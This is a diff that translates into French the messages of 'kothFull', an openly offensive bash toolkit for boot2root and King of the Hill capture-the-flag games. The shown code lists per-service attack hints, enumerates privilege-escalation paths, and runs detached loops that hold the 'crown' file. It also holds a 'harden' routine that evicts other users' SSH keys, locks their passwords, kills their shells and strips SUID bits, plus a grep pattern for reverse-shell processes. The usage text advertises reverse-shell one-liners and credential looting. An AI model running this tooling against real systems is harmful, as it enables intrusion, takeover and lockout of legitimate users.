-        25|110|143) b=$(_banner "$t" "$p"); [ -n "$b" ] && say "banner: $b"; findg 2 "mail:$p — VRFY enum, creds reuse";;
-        53)  findg 1 "dns:$p — dig axfr @$t DOMAIN (zone transfer)";;
-        389|636) findg 1 "ldap:$p — anonymous bind ldapsearch -x -H ldap://$t";;
-        4369) findg 1 "epmd:$p — erlang cookie brute";;
-        9418) findg 0 "git-daemon:$p — git clone git://$t/ loot source";;
-        *)   b=$(_banner "$t" "$p"); [ -n "$b" ] && say "banner: $b"; findg 2 "unknown:$p — nc -nv $t $p, searchsploit";;
+        25|110|143) b=$(_banner "$t" "$p"); [ -n "$b" ] && say "bannière : $b"; findg 2 "mail:$p — énumération VRFY, réutilisation d'identifiants";;
+        53)  findg 1 "dns:$p — dig axfr @$t DOMAINE (transfert de zone)";;
+        389|636) findg 1 "ldap:$p — bind anonyme ldapsearch -x -H ldap://$t";;
+        4369) findg 1 "epmd:$p — brute force du cookie erlang";;
+        9418) findg 0 "git-daemon:$p — git clone git://$t/ fouillez le code source";;
+        *)   b=$(_banner "$t" "$p"); [ -n "$b" ] && say "bannière : $b"; findg 2 "inconnu:$p — nc -nv $t $p, searchsploit";;
         esac
     done
 
-    echo; say "$(hdr "ATTACK PLAN (priority)")"
+    echo; say "$(hdr "PLAN D'ATTAQUE (priorité)")"
     i=1
     for f in "${FINDINGS[@]}"; do sev="${f%%|*}"; txt="${f#*|}"
         [ "$sev" = 0 ] && { say "  $(printf '\033[31m%s. [CRIT]\033[0m' $i) $txt"; i=$((i+1)); }; done
     for f in "${FINDINGS[@]}"; do sev="${f%%|*}"; txt="${f#*|}"
-        [ "$sev" = 1 ] && { say "  $i. [med]  $txt"; i=$((i+1)); }; done
+        [ "$sev" = 1 ] && { say "  $i. [moy]  $txt"; i=$((i+1)); }; done
     say ""
-    say "report saved: $STATE_DIR/auto.txt — hit a [CRIT], then 'kothFull privesc' + 'kothFull creds' on the shell"
+    say "rapport enregistré : $STATE_DIR/auto.txt — exploitez un [CRIT], puis 'kothFull privesc' + 'kothFull creds' sur le shell"
 }
 
 # ============================================================ KOTH
 cmd_grab() {
     need_name
-    info "grabbing crown as '$NAME' every ${INTERVAL}s — ctrl-c to stop"
+    info "je pose la couronne sous '$NAME' toutes les ${INTERVAL}s — ctrl-c pour arrêter"
     while :; do printf '%s\n' "$NAME" > "$KING" 2>/dev/null; sleep "$INTERVAL"; done
 }
 cmd_grabd() {
-    need_name; is_root || warn "not root — writes to $KING may fail"
+    need_name; is_root || warn "pas root — l'écriture dans $KING peut échouer"
     mkdir -p "$STATE_DIR"
-    [ -f "$STATE_DIR/grab.pid" ] && kill -0 "$(cat "$STATE_DIR/grab.pid")" 2>/dev/null && die "already running"
+    [ -f "$STATE_DIR/grab.pid" ] && kill -0 "$(cat "$STATE_DIR/grab.pid")" 2>/dev/null && die "déjà en cours"
     KOTHFULL_NAME="$NAME" KOTHFULL_KING="$KING" KOTHFULL_INTERVAL="$INTERVAL" setsid nohup "$0" grab >/dev/null 2>&1 &
-    echo $! > "$STATE_DIR/grab.pid"; info "crown loop detached (pid $!)"
+    echo $! > "$STATE_DIR/grab.pid"; info "boucle couronne détachée (pid $!)"
 }
 cmd_stop() {
-    [ -f "$STATE_DIR/grab.pid" ] && { kill "$(cat "$STATE_DIR/grab.pid")" 2>/dev/null && info "crown loop stopped"; rm -f "$STATE_DIR/grab.pid"; }
-    [ -f "$STATE_DIR/parry.pid" ] && { kill "$(cat "$STATE_DIR/parry.pid")" 2>/dev/null && info "parry stopped"; rm -f "$STATE_DIR/parry.pid"; }
+    [ -f "$STATE_DIR/grab.pid" ] && { kill "$(cat "$STATE_DIR/grab.pid")" 2>/dev/null && info "boucle couronne arrêtée"; rm -f "$STATE_DIR/grab.pid"; }
+    [ -f "$STATE_DIR/parry.pid" ] && { kill "$(cat "$STATE_DIR/parry.pid")" 2>/dev/null && info "parry arrêté"; rm -f "$STATE_DIR/parry.pid"; }
 }
 cmd_recon() {
-    hdr "who"; w 2>/dev/null | head -8
-    hdr "uid0 accounts"; awk -F: '$3==0' /etc/passwd
-    hdr "king"; ls -la "$KING" 2>/dev/null; cat "$KING" 2>/dev/null
-    hdr "listeners"; (ss -tlnp 2>/dev/null || netstat -tlnp 2>/dev/null) | head -20
-    hdr "ssh keys"; for d in /root/.ssh /home/*/.ssh; do [ -d "$d" ] && ls -la "$d" 2>/dev/null; done
-    hdr "SUID (non-standard)"
+    hdr "qui"; w 2>/dev/null | head -8
+    hdr "comptes uid0"; awk -F: '$3==0' /etc/passwd
+    hdr "couronne"; ls -la "$KING" 2>/dev/null; cat "$KING" 2>/dev/null
+    hdr "écoutes"; (ss -tlnp 2>/dev/null || netstat -tlnp 2>/dev/null) | head -20
+    hdr "clés ssh"; for d in /root/.ssh /home/*/.ssh; do [ -d "$d" ] && ls -la "$d" 2>/dev/null; done
+    hdr "SUID (non standards)"
     find / -xdev -perm -4000 -type f 2>/dev/null | grep -vE '^/(usr/)?(bin|sbin)/(su|sudo|passwd|mount|umount|ping|chsh|chfn|newgrp|gpasswd|ssh-agent|pkexec|polkit-agent-helper-1|unix_chkpwd|pt_chown|dbus-daemon-launch-helper|Xorg|snap-confine|login|crontab|at|chage|expiry|fusermount3?|ntfs-3g|ksu|staprun|tcpdump|wireshark|userhelper|squid|pam_timestamp_check|sudoedit|wall|write|screen|mtr|traceroute)$' | head -30
     hdr "caps"; getcap -r / 2>/dev/null | head -10
     hdr "docker.sock"; ls -la /var/run/docker.sock /run/docker.sock 2>/dev/null
     hdr "crons"; cat /etc/crontab 2>/dev/null | grep -vE '^#|^$' | head -10; ls /var/spool/cron 2>/dev/null
-    hdr "suspicious procs"; ps aux 2>/dev/null | grep -iE 'nc |ncat|socat|bash -i|sh -i|/dev/tcp|python[0-9]? .*reverse|miner' | grep -v grep | head -10
-    warn "GTFOBins: any SUID above → gtfobins.github.io = one command to root"
+    hdr "processus suspects"; ps aux 2>/dev/null | grep -iE 'nc |ncat|socat|bash -i|sh -i|/dev/tcp|python[0-9]? .*reverse|miner' | grep -v grep | head -10
+    warn "GTFOBins : n'importe quel SUID ci-dessus → gtfobins.github.io = une commande vers root"
 }
 cmd_harden() {
-    is_root || die "harden needs root"; need_name
+    is_root || die "harden nécessite root"; need_name
     local me="${SUDO_USER:-$(logname 2>/dev/null || echo root)}"
-    info "hardening — preserving: root + $me"
+    info "durcissement — préservés : root + $me"
     mkdir -p "$STATE_DIR/evicted"
     for kd in /home/*/.ssh; do
         u="${kd%/.*}"; u="${u#/home/}"; [ "$u" = "$me" ] && continue
-        [ -f "$kd/authorized_keys" ] && mv "$kd/authorized_keys" "$STATE_DIR/evicted/$u.keys" 2>/dev/null && info "evicted keys: $u"
+        [ -f "$kd/authorized_keys" ] && mv "$kd/authorized_keys" "$STATE_DIR/evicted/$u.keys" 2>/dev/null && info "clés évincées : $u"
     done
     while IFS=: read -r u _ uid _ _ _ sh; do
         case "$u" in root|"$me"|sync|shutdown|halt|operator) continue;; esac
         [ "$uid" -ge 1000 ] || case "$sh" in */sh|*/bash) ;; *) continue;; esac
         usermod -L "$u" 2>/dev/null
     done < /etc/passwd
-    info "other passwords locked"
+    info "autres mots de passe verrouillés"
     local hitlist="gdb python python2 python3 perl ruby nc ncat netcat socat php node lua vim nvim less more find awk gawk busybox docker env expect ftp jq xxd od tee strace ltrace tar zip unzip cp mv chmod chown dash zsh curl wget openssl base64 ssh-keygen"
     local n=0
     for pat in $hitlist; do for f in /usr/bin/$pat /bin/$pat /usr/local/bin/$pat /usr/sbin/$pat; do
         [ -u "$f" ] && chmod u-s "$f" 2>/dev/null && n=$((n+1)); done; done
-    info "stripped SUID from $n binaries"
-    for sock in /var/run/docker.sock /run/docker.sock; do [ -e "$sock" ] && chmod 600 "$sock" && info "locked $sock"; done
+    info "SUID retiré de $n binaires"
+    for sock in /var/run/docker.sock /run/docker.sock; do [ -e "$sock" ] && chmod 600 "$sock" && info "verrouillé $sock"; done
     local k=0
     for pid in $(ps -eo pid,user,comm 2>/dev/null | awk '$3~/^(bash|sh|dash|zsh|python[0-9.]*|nc|ncat|socat|perl|ruby)$/{print $1":"$2}'); do
         p="${pid%%:*}"; u="${pid##*:}"; { [ "$u" = root ] || [ "$u" = "$me" ]; } && continue; [ "$p" = $$ ] && continue
         kill -9 "$p" 2>/dev/null && k=$((k+1))
     done
-    info "killed $k foreign shells"
+    info "$k shells étrangers tués"
     if have chattr && [ -f "$KING" ]; then
         printf '%s\n' "$NAME" > "$KING" 2>/dev/null
-        chattr +i "$KING" 2>/dev/null && info "king.txt immutable" || warn "chattr +i failed"
+        chattr +i "$KING" 2>/dev/null && info "king.txt immuable" || warn "échec de chattr +i"
     fi
     for c in /var/spool/cron/* /var/spool/cron/crontabs/*; do
         [ -f "$c" ] || continue; u="${c##*/}"; { [ "$u" = root ] || [ "$u" = "$me" ]; } && continue
-        mv "$c" "$STATE_DIR/evicted/cron-$u" 2>/dev/null && info "evicted crontab: $u"
+        mv "$c" "$STATE_DIR/evicted/cron-$u" 2>/dev/null && info "crontab évincée : $u"
     done
-    info "done — 'kothFull grabd $NAME' then 'kothFull parryd $NAME'"
+    info "terminé — 'kothFull grabd $NAME' puis 'kothFull parryd $NAME'"
 }
-cmd_unim() { chattr -i "$KING" 2>/dev/null && info "mutable again" || warn "nothing"; }
+cmd_unim() { chattr -i "$KING" 2>/dev/null && info "de nouveau modifiable" || warn "rien à faire"; }
 cmd_parry() {
-    is_root || die "parry needs root"; need_name; mkdir -p "$STATE_DIR"
+    is_root || die "parry nécessite root"; need_name; mkdir -p "$STATE_DIR"
     snap() { {
         awk -F: '{print $1":"$3":"$6}' /etc/passwd 2>/dev/null | sort; echo ---keys
         for d in /root/.ssh /home/*/.ssh; do [ -f "$d/authorized_keys" ] && md5sum "$d/authorized_keys" 2>/dev/null; done
         echo ---crons; cat /etc/crontab /etc/cron.d/* /var/spool/cron/* /var/spool/cron/crontabs/* 2>/dev/null | md5sum
         echo ---suid; find / -xdev -perm -4000 -type f 2>/dev/null | sort | md5sum; } ; }
-    [ -f "$STATE_DIR/baseline" ] || { snap > "$STATE_DIR/baseline"; info "baseline saved"; }
-    info "parry watching every ${INTERVAL}s"
+    [ -f "$STATE_DIR/baseline" ] || { snap > "$STATE_DIR/baseline"; info "base de référence enregistrée"; }
+    info "parry surveille toutes les ${INTERVAL}s"
     while :; do
         snap > "$STATE_DIR/now"
         if ! cmp -s "$STATE_DIR/baseline" "$STATE_DIR/now"; then
-            warn "$(date +%H:%M:%S) persistence change — countering"
+            warn "$(date +%H:%M:%S) changement de persistance — contre-mesure"
             while IFS=: read -r u _ uid _; do
-                [ "$uid" = 0 ] && [ "$u" != root ] && { warn "rogue uid0: $u"; usermod -L "$u"; usermod -s /usr/sbin/nologin "$u"; }
+                [ "$uid" = 0 ] && [ "$u" != root ] && { warn "uid0 pirate : $u"; usermod -L "$u"; usermod -s /usr/sbin/nologin "$u"; }
             done < /etc/passwd
             for kd in /home/*/.ssh; do [ -f "$kd/authorized_keys" ] && {
                 cur=$(md5sum "$kd/authorized_keys" | awk '{print $1}')
-                grep -q "$cur" "$STATE_DIR/baseline" || { warn "foreign keys: $kd"; rm -f "$kd/authorized_keys"; }; }; done
+                grep -q "$cur" "$STATE_DIR/baseline" || { warn "clés étrangères : $kd"; rm -f "$kd/authorized_keys"; }; }; done
             find / -xdev -perm -4000 -type f 2>/dev/null | while read -r f; do
-                grep -qxF "$f" "$STATE_DIR/suid-baseline" 2>/dev/null || { case "$f" in */su|*/sudo) continue;; esac; chmod u-s "$f" && warn "stripped SUID: $f"; }
+                grep -qxF "$f" "$STATE_DIR/suid-baseline" 2>/dev/null || { case "$f" in */su|*/sudo) continue;; esac; chmod u-s "$f" && warn "SUID retiré : $f"; }
             done
-            [ -f "$KING" ] && ! grep -qxF "$NAME" "$KING" && { chattr -i "$KING"; printf '%s\n' "$NAME" > "$KING"; chattr +i "$KING"; warn "crown rewritten"; }
+            [ -f "$KING" ] && ! grep -qxF "$NAME" "$KING" && { chattr -i "$KING"; printf '%s\n' "$NAME" > "$KING"; chattr +i "$KING"; warn "couronne réécrite"; }
             snap > "$STATE_DIR/baseline"
         fi
         sleep "$INTERVAL"
@@ -467,48 +467,48 @@ cmd_parryd() {
     need_name; mkdir -p "$STATE_DIR"
     find / -xdev -perm -4000 -type f 2>/dev/null | sort > "$STATE_DIR/suid-baseline"
     KOTHFULL_NAME="$NAME" KOTHFULL_KING="$KING" KOTHFULL_INTERVAL="$INTERVAL" setsid nohup "$0" parry >"$STATE_DIR/parry.log" 2>&1 &
-    echo $! > "$STATE_DIR/parry.pid"; info "parry detached (pid $!)"
+    echo $! > "$STATE_DIR/parry.pid"; info "parry détaché (pid $!)"
 }
 cmd_status() {
-    echo "king:  $(cat "$KING" 2>/dev/null || echo '<unreadable>')"
-    echo "grab:  $([ -f "$STATE_DIR/grab.pid" ] && kill -0 "$(cat "$STATE_DIR/grab.pid" 2>/dev/null)" 2>/dev/null && echo running || echo stopped)"
-    echo "parry: $([ -f "$STATE_DIR/parry.pid" ] && kill -0 "$(cat "$STATE_DIR/parry.pid" 2>/dev/null)" 2>/dev/null && echo running || echo stopped)"
-    echo "who:   $(who 2>/dev/null | awk '{print $1}' | sort -u | tr '\n' ' ')"
+    echo "couronne : $(cat "$KING" 2>/dev/null || echo '<illisible>')"
+    echo "grab :     $([ -f "$STATE_DIR/grab.pid" ] && kill -0 "$(cat "$STATE_DIR/grab.pid" 2>/dev/null)" 2>/dev/null && echo actif || echo arrêté)"
+    echo "parry :    $([ -f "$STATE_DIR/parry.pid" ] && kill -0 "$(cat "$STATE_DIR/parry.pid" 2>/dev/null)" 2>/dev/null && echo actif || echo arrêté)"
+    echo "qui :      $(who 2>/dev/null | awk '{print $1}' | sort -u | tr '\n' ' ')"
 }
-cmd_install() { cp "$0" /usr/local/bin/kothFull && chmod +x /usr/local/bin/kothFull && info "installed /usr/local/bin/kothFull" || die "need root"; }
+cmd_install() { cp "$0" /usr/local/bin/kothFull && chmod +x /usr/local/bin/kothFull && info "installé dans /usr/local/bin/kothFull" || die "nécessite root"; }
 
 usage() { cat <<EOF
-kothFull v$VERSION — boot2root + King of the Hill toolkit (no AI, no deps)
+kothFull v$VERSION — boîte à outils boot2root + King of the Hill (pas d'IA, pas de dépendances)
 
-ONE-SHOT:
-  auto <target> [full] [-v] FULL PIPELINE — scan, fingerprint, auto-test
-                            quick wins (anon ftp, redis, docker api, smb
-                            null, nfs, rsync, mongo, elastic…), prints a
-                            prioritized ATTACK PLAN + saves report
+COUP D'UN SEUL :
+  auto <cible> [full] [-v]   PIPELINE COMPLET — scan, empreinte, test auto des
+                            gains rapides (ftp anon, redis, docker api, smb
+                            null, nfs, rsync, mongo, elastic…), affiche un
+                            PLAN D'ATTAQUE priorisé + enregistre le rapport
 
-ATTACK (manual):
-  scan <t> [full] [-p ports] port scan (nmap or bash /dev/tcp)
-  enum <target>             per-service fingerprint + first-try hints
-  web <url> [-w wordlist]   headers, std files, dirbust (custom list ok)
-  rev <lhost> [port]        reverse shell one-liners (all langs, b64 wrapper)
-  listen [port]             nc listener (rlwrap auto) + tty hint
-  tty                       tty upgrade cheat sheet
-  privesc                   local privesc enum (sudo -l, SUID, caps, crons, PATH)
-  creds                     loot creds (configs, history, keys, dbs)
+ATTAQUE (manuel) :
+  scan <c> [full] [-p ports] scan de ports (nmap ou bash /dev/tcp)
+  enum <cible>              empreinte par service + indices de premier essai
+  web <url> [-w liste]      en-têtes, fichiers standards, dirbust (liste perso ok)
+  rev <lhost> [port]        reverse shells en une ligne (tous langages, wrapper b64)
+  listen [port]             écouteur nc (rlwrap auto) + indice tty
+  tty                       aide-mémoire d'amélioration du tty
+  privesc                   énumération privesc locale (sudo -l, SUID, caps, crons, PATH)
+  creds                     récolte d'identifiants (configs, historique, clés, bases)
 
-KOTH (crown):
-  recon                     10s box layout: privesc, adversaries, listeners
-  grab  <name>              crown loop foreground
-  grabd <name>              crown loop detached (survives logout)
-  harden <name>             evict keys/shells, strip SUID, lock passwords
-  parry <name>              anti-backdoor watch (auto-revert persistence)
-  parryd <name>             same, detached
-  status / stop / unim      crown state / stop loops / chattr -i
+KOTH (couronne) :
+  recon                     vue de la machine en 10 s : privesc, adversaires, écoutes
+  grab  <nom>               boucle couronne au premier plan
+  grabd <nom>               boucle couronne détachée (survit à la déconnexion)
+  harden <nom>              évince clés/shells, retire les SUID, verrouille les mots de passe
+  parry <nom>               surveillance anti-backdoor (annule la persistance)
+  parryd <nom>              idem, détaché
+  status / stop / unim      état couronne / arrête les boucles / chattr -i
   install                   → /usr/local/bin/kothFull
 
-env: KOTHFULL_NAME KOTHFULL_KING KOTHFULL_INTERVAL KOTHFULL_LHOST
-kothFull flow:  scan → enum → web → rev → listen → privesc → creds → root
-koth flow: recon → root → harden you → grabd you → parryd you
+env : KOTHFULL_NAME KOTHFULL_KING KOTHFULL_INTERVAL KOTHFULL_LHOST
+flux kothFull :  scan → enum → web → rev → listen → privesc → creds → root
+flux koth : recon → root → harden you → grabd you → parryd you
 EOF
 }
 
@@ -524,5 +524,5 @@ case "$CMD" in
     status) cmd_status;;    stop) cmd_stop;;        unim) cmd_unim;;
     install) cmd_install;;
     ""|-h|--help|help) usage;;
-    *) die "unknown '$CMD' — kothFull help";;
+    *) die "commande inconnue '$CMD' — kothFull help";;
 esac
